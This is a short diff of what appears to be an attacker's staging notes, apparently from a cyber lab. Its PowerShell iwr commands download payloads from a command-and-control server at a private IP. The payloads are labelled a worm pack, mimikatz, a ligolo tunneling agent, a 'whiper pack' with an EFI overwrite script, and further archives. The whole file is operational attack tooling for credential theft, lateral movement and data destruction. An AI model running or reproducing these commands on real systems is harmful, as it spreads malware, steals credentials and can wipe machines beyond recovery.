@@ -1,12 +1,21 @@
-iwr "http://172.16.50.169:8080/PS1-er/GO-CRAZY/goCrazyNoisey.exe" -o goCrazyNoisey.exe;
+worm pack:
+iwr "http://172.16.50.169:8080/C2-app/PS1-er/GO-CRAZY/goCrazyNoisey.exe" -o goCrazyNoisey.exe;
 iwr "http://172.16.50.169:8080/C2-app/PY-er/CAM/EXE-er/camGobblerAgent.exe" -o camGobblerAgent.exe
+
+mimikatz:
 iwr "http://172.16.50.169:8080/LeatherJacket.exe" -o LeatherJacket.exe
-iwr "https://github.com/Yonatan1717/cyberlab/raw/refs/heads/main/EDA_lokkefiler.zip" -o EDA_lokkefiler.zip
+
+ligolo agent:
+iwr "http://172.16.50.169:8080/net_svc.exe" -o net_svc.exe
 
 
+whiper pack:
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/overEFI.ps1" -o overEFI.ps1;
 iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
 
+
+EDA:
+iwr "http://172.16.50.169:8080/C2-app/EDA_huss.zip" -o EDA_huss.zip
 
 
 
